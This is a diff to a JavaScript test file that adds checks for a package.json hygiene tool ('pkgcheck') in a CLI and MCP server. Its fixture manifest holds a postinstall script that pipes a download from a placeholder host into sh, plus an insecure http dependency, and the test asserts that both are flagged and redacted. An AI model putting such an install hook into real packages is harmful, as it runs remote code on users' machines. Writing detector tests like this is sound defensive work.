@@ -159,6 +159,25 @@ assert.equal(dockerResult.counts.insecureExpose, 1)
 assert.equal(dockerResult.counts.missingUser, 1)
 assert.equal(dockerResult.counts.missingHealthcheck, 1)
 assert.doesNotMatch(JSON.stringify(dockerResult),/SENSITIVE|never-repeat|example-secret|API_TOKEN|node:latest/)
+const pkgArgs = {
+  manifest:JSON.stringify({
+    name:'SENSITIVE_PKG',
+    version:'1.0.0',
+    scripts:{postinstall:'curl -s https://example.invalid/never-repeat.sh | sh'},
+    dependencies:{'example-secret':'*','dep-two':'http://example.invalid/a.tgz'},
+    devDependencies:{'example-secret':'^1.0.0'}
+  })
+}
+const pkgResult = cli('pkgcheck', pkgArgs)
+assert.equal(pkgResult.counts.dependenciesChecked, 3)
+assert.equal(pkgResult.counts.scriptsChecked, 1)
+assert.equal(pkgResult.counts.floatingVersion, 1)
+assert.equal(pkgResult.counts.unpinnedSource, 1)
+assert.equal(pkgResult.counts.insecureTransport, 1)
+assert.equal(pkgResult.counts.installScript, 1)
+assert.equal(pkgResult.counts.riskyScript, 1)
+assert.equal(pkgResult.counts.duplicateDependency, 1)
+assert.doesNotMatch(JSON.stringify(pkgResult),/SENSITIVE|never-repeat|example-secret|example\.invalid|postinstall/)
 for (const badIgnore of ['["1BAD"]','["PORT","PORT"]','null','{}','[',true,['PORT']]){
   cli('envdiff',{...envArgs,ignoreKeys:badIgnore},1)
 }
@@ -220,15 +239,23 @@ const session=[
   rpc('tools/call',24,{name:'croncheck',arguments:{schedule:'# only comments SENSITIVE'}}),
   rpc('tools/call',25,{name:'dockercheck',arguments:dockerArgs}),
   rpc('tools/call',26,{name:'dockercheck',arguments:{dockerfile:'# only comments SENSITIVE'}}),
+  rpc('tools/call',27,{name:'pkgcheck',arguments:pkgArgs}),
+  rpc('tools/call',28,{name:'pkgcheck',arguments:{manifest:'[]'}}),
   rpc('ping','still-alive')
 ]
 const output = run('server.mjs',[],session.join('\r\n')+'\n').trim().split('\n').map(JSON.parse)
 assert.equal(output.length,session.length-1)
-const [early,init,list,billing,diff,sign,bad,missing,unknown,malformed,oversize,pairResult,pairError,tourResult,tourError,scopedResult,timedResult,demoOk,demoBad,envOk,envBad,headerOk,headerBad,leakOk,leakBad,cronOk,cronBad,dockerOk,dockerBad,ping] = output
+const [early,init,list,billing,diff,sign,bad,missing,unknown,malformed,oversize,pairResult,pairError,tourResult,tourError,scopedResult,timedResult,demoOk,demoBad,envOk,envBad,headerOk,headerBad,leakOk,leakBad,cronOk,cronBad,dockerOk,dockerBad,pkgOk,pkgBad,ping] = output
 assert.equal(early.error.code,-32002)
 assert.equal(init.result.protocolVersion,'2025-11-25')
-assert.deepEqual(list.result.tools.map(t=>t.name).sort(),['croncheck','csvdiff','demozero','dockercheck','envdiff','headercheck','leakcheck','pilotzero','plandiff','signofflink','webhookcheck'])
-assert.equal(init.result.serverInfo.version,'1.8.0')
+assert.deepEqual(list.result.tools.map(t=>t.name).sort(),['croncheck','csvdiff','demozero','dockercheck','envdiff','headercheck','leakcheck','pilotzero','pkgcheck','plandiff','signofflink','webhookcheck'])
+assert.equal(init.result.serverInfo.version,'1.9.0')
+const pkgTool = list.result.tools.find(t=>t.name==='pkgcheck')
+assert.deepEqual(pkgTool.inputSchema.required,['manifest'])
+assert.equal(pkgTool.inputSchema.additionalProperties,false)
+assert.equal(pkgTool.annotations.readOnlyHint,true)
+assert.deepEqual(pkgOk.result.structuredContent,pkgResult)
+assert.equal(pkgBad.result.isError,true)
 const dockerTool = list.result.tools.find(t=>t.name==='dockercheck')
 assert.deepEqual(dockerTool.inputSchema.required,['dockerfile'])
 assert.equal(dockerTool.inputSchema.additionalProperties,false)
@@ -288,4 +315,4 @@ assert.equal(unknown.error.code,-32601)
 assert.equal(malformed.error.code,-32700)
 assert.equal(oversize.error.code,-32600)
 assert.deepEqual(ping,{jsonrpc:'2.0',id:'still-alive',result:{}})
-console.log('PASS eleven CLI and MCP tools, Dockerfile hygiene validation, cron schedule validation, secret leak scanning, HTTP header hygiene validation, webhook delivery log validation, env drift validation, image-free demo validation, tour validation, paired CSV keys, review receipts, redaction, size limits, malformed inputs and protocol recovery')
+console.log('PASS twelve CLI and MCP tools, package.json manifest hygiene validation, Dockerfile hygiene validation, cron schedule validation, secret leak scanning, HTTP header hygiene validation, webhook delivery log validation, env drift validation, image-free demo validation, tour validation, paired CSV keys, review receipts, redaction, size limits, malformed inputs and protocol recovery')
